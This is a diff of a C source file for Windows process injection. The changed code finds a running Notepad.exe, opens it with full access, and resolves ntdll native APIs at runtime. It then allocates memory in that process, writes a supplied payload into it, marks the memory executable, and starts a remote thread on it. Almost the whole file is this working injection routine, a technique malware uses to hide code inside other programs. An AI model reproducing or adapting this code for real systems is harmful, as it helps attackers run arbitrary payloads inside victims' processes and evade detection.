@@ -1,116 +1,137 @@
 #include "NativeApiInjection.h"
 
-BOOL CreateTargetProcess
+HANDLE
+FetchRemoteProcessHandle
 (
-	_In_ LPCWSTR TargetProcessPath,
-	_Out_ HANDLE* ProcessHandle,
-	_Out_ HANDLE* ThreadHandle
+	_In_ LPCWSTR TargetProcess
 )
 {
 
-	STARTUPINFOW si = { 0 };
-	PROCESS_INFORMATION pi = { 0 };
+	HANDLE			SnapHandle		= NULL;
+	HANDLE			ProcessHandle	= NULL;
+	PROCESSENTRY32W pe32			= { 0 };
 
-	RtlSecureZeroMemory(&si, sizeof(STARTUPINFOW));
-	RtlSecureZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
-	si.cb = sizeof(STARTUPINFOW);
+	pe32.dwSize						= sizeof(pe32);
 
-	if (!CreateProcessW(TargetProcessPath, NULL, NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi))
+	if ((SnapHandle = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0)) == NULL)
 	{
-		WARN("Failed To Create Process: %ls", TargetProcessPath);
-		PRINT_ERROR("CreateProcessW");
-		return FALSE; // no point of continuing if we can't even create the process
+		PRINT_ERROR("CreateToolhelp32Snapshot");
+		return NULL;
 	}
 
-	INFO("[0x%p] Process Handle", pi.hProcess);
-	INFO("\t\t\t\\___ [%ld] ProcessId", pi.dwProcessId);
-	INFO("[0x%p] Thread Handle", pi.hThread);
-	INFO("\t\t\t\\___ [%ld] ThreadId", pi.dwThreadId);
+	if (!Process32FirstW(SnapHandle, &pe32))
+	{
+		PRINT_ERROR("Process32FirstW");
+		CloseHandle(SnapHandle);
+		return NULL;
+	}
 
-	*ProcessHandle = pi.hProcess;
-	*ThreadHandle = pi.hThread;
+	do
+	{
+		if (_wcsicmp(pe32.szExeFile, TargetProcess) == 0)
+		{
 
-	return TRUE;
+			if ((ProcessHandle = OpenProcess(PROCESS_ALL_ACCESS, FALSE, pe32.th32ProcessID)) == NULL)
+			{
+				PRINT_ERROR("OpenProcess");
+				CloseHandle(SnapHandle);
+				return NULL;
+			}
+
+			CloseHandle(SnapHandle);
+
+			return (ProcessHandle != NULL) ? ProcessHandle : NULL;
+
+			break;
+		}
+
+	} while (Process32NextW(SnapHandle, &pe32));
+
+
+	if (SnapHandle != NULL && SnapHandle != INVALID_HANDLE_VALUE)
+		CloseHandle(SnapHandle);
+
+	return NULL;
 
 }
 
-BOOL NativeApiInjection
+BOOLEAN
+NativeApiInjection
 (
 	_In_ PVOID Payload,
-	_In_ SIZE_T PayloadSize,
-	_In_ HANDLE ProcessHandle,
-	_In_ HANDLE ThreadHandle
+	_In_ SIZE_T PayloadSize
 )
 {
 
-	NTSTATUS Status			= STATUS_SUCCESS;
-	BOOL State				= TRUE;
-	PVOID PayloadBuffer		= NULL;
-	HMODULE Ntdll			= NULL;
-	OBJECT_ATTRIBUTES OA	= { 0 };
-	DWORD dwOldProtection	= 0;
-	SIZE_T BytesWritten		= 0;
-	SIZE_T RegionSize = PayloadSize;
+	NTSTATUS			Status				= STATUS_SUCCESS;
+	BOOL				State				= TRUE;
+
+	HANDLE				ProcessHandle		= NULL;
+	HANDLE				ThreadHandle		= NULL;
+	PVOID				PayloadBuffer		= NULL;
+	HMODULE				Ntdll				= NULL;
+
+	OBJECT_ATTRIBUTES	OA					= { 0 };
+	NativeApis			NtApis				= { 0 };
+
+	DWORD				OldProtection		= 0;
+	SIZE_T				BytesWritten		= 0;
+	SIZE_T				RegionSize			= PayloadSize;
 
 	RtlSecureZeroMemory(&OA, sizeof(OBJECT_ATTRIBUTES));
 	OA.Length = sizeof(OBJECT_ATTRIBUTES);
 
-	if (!(Ntdll = GetModuleHandleW(L"Ntdll.dll")) || Ntdll == NULL)
+	if ((ProcessHandle = FetchRemoteProcessHandle(L"Notepad.exe")) == NULL)
 	{
-		WARN("Failed To Get a Handle to Ntdll.dll!");
-		PRINT_ERROR("GetModuleHandleW");
-		return FALSE; // no point of continuing
+		PRINT_ERROR("FetchRemoteProcessHandle");
+		return FALSE;
 	}
 
-	LOADAPI(fn_NtCreateThreadEx,		Ntdll, NtCreateThreadEx			);		/*>> Create a New Thread Pointing to Newly Allocated Buffer */
-	LOADAPI(fn_NtAllocateVirtualMemory, Ntdll, NtAllocateVirtualMemory	);		/*>> Allocate a Block of Virtual Memory to a Process		*/
-	LOADAPI(fn_NtProtectVirtualMemory,	Ntdll, NtProtectVirtualMemory	);		/*>> Change Memory Protections of Respective Memory Block	*/
-	LOADAPI(fn_NtWriteVirtualMemory,	Ntdll, NtWriteVirtualMemory		);		/*>> Write a Block of Virtual Memory to a Process			*/
-	LOADAPI(fn_NtFreeVirtualMemory,		Ntdll, NtFreeVirtualMemory		);		/*>> Free Virtual Memory									*/
-	LOADAPI(fn_NtWaitForSingleObject,	Ntdll, NtWaitForSingleObject	);		/*>> Wait For Thread To Finish								*/
-
-	if (!NT_SUCCESS(Status = NtAllocateVirtualMemory(ProcessHandle, &PayloadBuffer, 0, &PayloadSize, (MEM_COMMIT | MEM_RESERVE), PAGE_READWRITE)))
+	if (!(Ntdll = GetModuleHandleW(L"Ntdll.dll")) || Ntdll == NULL)
 	{
-		WARN("Failed To Allocate %zu Bytes To Target Process!", PayloadSize);
+		PRINT_ERROR("GetModuleHandleW");
+		return FALSE;
+	}
+
+	NtApis.NtAllocateVirtualMemory	= (NtAllocateVirtualMemory)GetProcAddress(Ntdll, "NtAllocateVirtualMemory");
+	NtApis.NtWriteVirtualMemory		= (NtWriteVirtualMemory)GetProcAddress(Ntdll, "NtWriteVirtualMemory");
+	NtApis.NtProtectVirtualMemory	= (NtProtectVirtualMemory)GetProcAddress(Ntdll, "NtProtectVirtualMemory");
+	NtApis.NtCreateThreadEx			= (NtCreateThreadEx)GetProcAddress(Ntdll, "NtCreateThreadEx");
+	NtApis.NtWaitForSingleObject	= (NtWaitForSingleObject)GetProcAddress(Ntdll, "NtWaitForSingleObject");
+	NtApis.NtFreeVirtualMemory		= (NtFreeVirtualMemory)GetProcAddress(Ntdll, "NtFreeVirtualMemory");
+
+	if (!NT_SUCCESS(Status = NtApis.NtAllocateVirtualMemory(ProcessHandle, &PayloadBuffer, 0, &PayloadSize, (MEM_COMMIT | MEM_RESERVE), PAGE_READWRITE)))
+	{
 		NTERROR("NtAllocateVirtualMemory", Status);
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("Allocated %zu Bytes To Target Process!", PayloadSize);
 	INFO("[0x%p] Payload Buffer Address", PayloadBuffer);
 
-	if (!NT_SUCCESS(Status = NtWriteVirtualMemory(ProcessHandle, PayloadBuffer, Payload, RegionSize, &BytesWritten)))
+	if (!NT_SUCCESS(Status = NtApis.NtWriteVirtualMemory(ProcessHandle, PayloadBuffer, Payload, RegionSize, &BytesWritten)))
 	{
-		WARN("Failed To Write %zu Bytes To Target Process!", PayloadSize);
 		NTERROR("NtWriteVirtualMemory", Status);
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("Successfully Wrote %zu Bytes to Target Process!", BytesWritten);
 	INFO("[0x%p] Payload Address", Payload);
 
-	if (!NT_SUCCESS(Status = NtProtectVirtualMemory(ProcessHandle, &PayloadBuffer, &PayloadSize, PAGE_EXECUTE_READ, &dwOldProtection)))
+	if (!NT_SUCCESS(Status = NtApis.NtProtectVirtualMemory(ProcessHandle, &PayloadBuffer, &PayloadSize, PAGE_EXECUTE_READ, &OldProtection)))
 	{
-		WARN("Failed To Change Memory Protection!");
 		NTERROR("NtProtectVirtualMemory", Status);
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("Changed Memory Protections! PAGE_READWRITE --> PAGE_EXECUTE_READ");
-
-	if (!NT_SUCCESS(Status = NtCreateThreadEx(&ThreadHandle, THREAD_ALL_ACCESS, &OA, ProcessHandle, PayloadBuffer, NULL, 0, 0, 0, 0, NULL)))
+	if (!NT_SUCCESS(Status = NtApis.NtCreateThreadEx(&ThreadHandle, THREAD_ALL_ACCESS, &OA, ProcessHandle, PayloadBuffer, NULL, 0, 0, 0, 0, NULL)))
 	{
-		WARN("Failed To Create a New Thread!");
 		NTERROR("NtCreateThreadEx", Status);
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("[0x%p] New Thread Created Pointing To Our Payload!", ThreadHandle);
 	INFO("Wait For Thread To Finish Executing...");
 
-	if (!NT_SUCCESS(Status = NtWaitForSingleObject(ThreadHandle, FALSE, NULL)))
+	if (!NT_SUCCESS(Status = NtApis.NtWaitForSingleObject(ThreadHandle, FALSE, NULL)))
 	{
-		WARN("Thread Failed To Finish Executing!");
 		NTERROR("NtWaitForSingleObject", Status);
 		State = FALSE; goto _END_FUNC;
 	}
@@ -119,14 +140,14 @@ BOOL NativeApiInjection
 
 _END_FUNC:
 
-	if (PayloadBuffer)
-		if (!NT_SUCCESS(Status = NtFreeVirtualMemory(ProcessHandle, &PayloadBuffer, &PayloadSize, MEM_RELEASE)))
+	if (PayloadBuffer != NULL)
+		if (!NT_SUCCESS(Status = NtApis.NtFreeVirtualMemory(ProcessHandle, &PayloadBuffer, &PayloadSize, MEM_RELEASE)))
 			WARN("Failed To Release Virtual Memory!");
 
-	if (ProcessHandle)
+	if (ProcessHandle != NULL && ProcessHandle != INVALID_HANDLE_VALUE)
 		CloseHandle(ProcessHandle);
 
-	if (ThreadHandle)
+	if (ThreadHandle != NULL && ThreadHandle != INVALID_HANDLE_VALUE)
 		CloseHandle(ThreadHandle);
 
 	return State;
